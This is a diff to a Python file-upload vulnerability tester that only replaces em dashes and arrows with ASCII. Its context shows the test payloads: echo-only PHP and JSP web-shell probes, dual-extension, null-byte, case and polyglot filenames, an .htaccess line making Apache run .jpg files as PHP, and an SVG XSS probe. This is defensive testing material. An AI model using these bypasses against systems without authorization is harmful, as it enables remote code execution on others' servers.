@@ -24,7 +24,7 @@ Sample output (abridged):
 
   [HIGH] dual_ext_php: photo.jpg.php | CT: image/jpeg
     Status: 200 | Accepted | "file saved" in response
-    Risk: Web shell upload — PHP execution via dual extension bypass
+    Risk: Web shell upload  -- PHP execution via dual extension bypass
 
   [MED] null_byte: photo.jpg%00.php | CT: image/jpeg
     Status: 200 | Accepted
@@ -33,7 +33,7 @@ Sample output (abridged):
   [SAFE] baseline: photo.jpg | CT: image/jpeg
     Status: 200 | Accepted | No dangerous extension
 
-  Summary: 4/12 HIGH, 2/12 MED — upload filtering is weak
+  Summary: 4/12 HIGH, 2/12 MED  -- upload filtering is weak
 
 Limitations:
   - Cannot verify server-side execution without browsing the uploaded path.
@@ -122,7 +122,7 @@ def build_multipart(
 
 
 # ---------------------------------------------------------------------------
-# Test case generation — 12 realistic attack vectors
+# Test case generation  -- 12 realistic attack vectors
 # ---------------------------------------------------------------------------
 
 # Magic bytes for polyglot payloads
@@ -130,7 +130,7 @@ JPEG_MAGIC = b"\xff\xd8\xff\xe0"      # JPEG SOI marker
 PNG_MAGIC = b"\x89PNG\r\n\x1a\n"      # PNG header
 GIF_MAGIC = b"GIF89a"                  # GIF header
 
-# Minimal PHP web shell payload (harmless — just echoes; proves execution)
+# Minimal PHP web shell payload (harmless  -- just echoes; proves execution)
 PHP_PAYLOAD = b'<?php echo "UPLOAD_TEST_EXEC"; ?>'
 JSP_PAYLOAD = b'<% out.println("UPLOAD_TEST_EXEC"); %>'
 
@@ -152,12 +152,12 @@ def build_tests(file_path: str) -> List[UploadTest]:
     polyglot_payload = JPEG_MAGIC + b"\x00" * 20 + PHP_PAYLOAD
 
     tests = [
-        # 1. Baseline — should be accepted; validates endpoint works
+        # 1. Baseline  -- should be accepted; validates endpoint works
         UploadTest(
             "baseline", base_name, guessed_type, payload,
-            "SAFE", "Normal upload — no dangerous extension",
+            "SAFE", "Normal upload  -- no dangerous extension",
         ),
-        # 2. Dual extension: image.jpg.php — Apache may execute as PHP
+        # 2. Dual extension: image.jpg.php  -- Apache may execute as PHP
         UploadTest(
             "dual_ext_php", f"{base_name}.php", guessed_type, payload,
             "HIGH", "Web shell via dual extension; Apache AddHandler may execute",
@@ -173,7 +173,7 @@ def build_tests(file_path: str) -> List[UploadTest]:
             "null_byte", f"{name_no_ext}.{ext_lower}%00.php", guessed_type, payload,
             "MED", "Null-byte truncation on legacy systems strips trailing extension",
         ),
-        # 5. Case variation: .PhP — Windows/IIS is case-insensitive
+        # 5. Case variation: .PhP  -- Windows/IIS is case-insensitive
         UploadTest(
             "case_variation", f"{name_no_ext}.PhP", guessed_type, payload,
             "HIGH", "Case-insensitive servers (IIS) may execute .PhP as PHP",
@@ -181,12 +181,12 @@ def build_tests(file_path: str) -> List[UploadTest]:
         # 6. MIME mismatch: send image filename with PHP content-type
         UploadTest(
             "mime_php", base_name, "application/x-php", payload,
-            "MED", "MIME type signals PHP but extension is safe — tests MIME-only filtering",
+            "MED", "MIME type signals PHP but extension is safe  -- tests MIME-only filtering",
         ),
         # 7. Reverse mismatch: .php filename with image MIME
         UploadTest(
             "ext_php_mime_img", f"{name_no_ext}.php", "image/jpeg", payload,
-            "HIGH", "Extension is .php but MIME says image — tests extension-only filtering",
+            "HIGH", "Extension is .php but MIME says image  -- tests extension-only filtering",
         ),
         # 8. Polyglot: valid JPEG magic bytes + embedded PHP
         # Why: magic-byte validation passes, but if served as PHP, code executes
@@ -194,24 +194,24 @@ def build_tests(file_path: str) -> List[UploadTest]:
             "polyglot_jpeg_php", f"{name_no_ext}.php.jpg", "image/jpeg", polyglot_payload,
             "HIGH", "Polyglot file passes magic-byte check but contains PHP code",
         ),
-        # 9. .htaccess upload — can reconfigure Apache to execute .jpg as PHP
+        # 9. .htaccess upload  -- can reconfigure Apache to execute .jpg as PHP
         UploadTest(
             "htaccess", ".htaccess", "text/plain",
             b'AddType application/x-httpd-php .jpg\n',
             "HIGH", ".htaccess can make server execute images as PHP",
         ),
-        # 10. SVG with XSS — SVG is XML and can contain JavaScript
+        # 10. SVG with XSS  -- SVG is XML and can contain JavaScript
         UploadTest(
             "svg_xss", f"{name_no_ext}.svg", "image/svg+xml",
             b'<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>',
-            "MED", "SVG with embedded JavaScript — stored XSS if served inline",
+            "MED", "SVG with embedded JavaScript  -- stored XSS if served inline",
         ),
         # 11. JSP extension (Java servers)
         UploadTest(
             "jsp_extension", f"{name_no_ext}.jsp", guessed_type, JSP_PAYLOAD,
             "HIGH", "JSP web shell on Java application servers (Tomcat, etc.)",
         ),
-        # 12. Oversized filename (255+ chars) — may cause truncation/errors
+        # 12. Oversized filename (255+ chars)  -- may cause truncation/errors
         UploadTest(
             "long_filename", "A" * 200 + ".php.jpg", guessed_type, payload,
             "LOW", "Long filename may cause truncation revealing .php extension",
@@ -356,16 +356,16 @@ def print_report(url: str, field: str, results: List[UploadResult]) -> None:
     print("How file upload attacks work:")
     print("  1. Attacker uploads a script (.php/.jsp) disguised as allowed type")
     print("  2. Server stores it under web root with executable extension")
-    print("  3. Attacker browses to uploaded file → remote code execution")
+    print("  3. Attacker browses to uploaded file -> remote code execution")
     print("  4. Web shell provides full server control (file read, DB access, pivot)")
     print()
     print("Common bypass techniques tested:")
-    print("  - Dual extensions (image.jpg.php) — Apache AddHandler confusion")
-    print("  - Null-byte (%00) — truncates path in C-based handlers")
-    print("  - Case tricks (.PhP) — bypasses regex on case-insensitive OS")
-    print("  - Polyglot files — valid image headers + embedded code")
-    print("  - .htaccess upload — reconfigures server to execute images")
-    print("  - SVG + JS — stored XSS via inline SVG rendering")
+    print("  - Dual extensions (image.jpg.php)  -- Apache AddHandler confusion")
+    print("  - Null-byte (%00)  -- truncates path in C-based handlers")
+    print("  - Case tricks (.PhP)  -- bypasses regex on case-insensitive OS")
+    print("  - Polyglot files  -- valid image headers + embedded code")
+    print("  - .htaccess upload  -- reconfigures server to execute images")
+    print("  - SVG + JS  -- stored XSS via inline SVG rendering")
     print()
     print("Defense strategies (layered):")
     print("  1. Allowlist extensions AND validate magic bytes (not just MIME)")
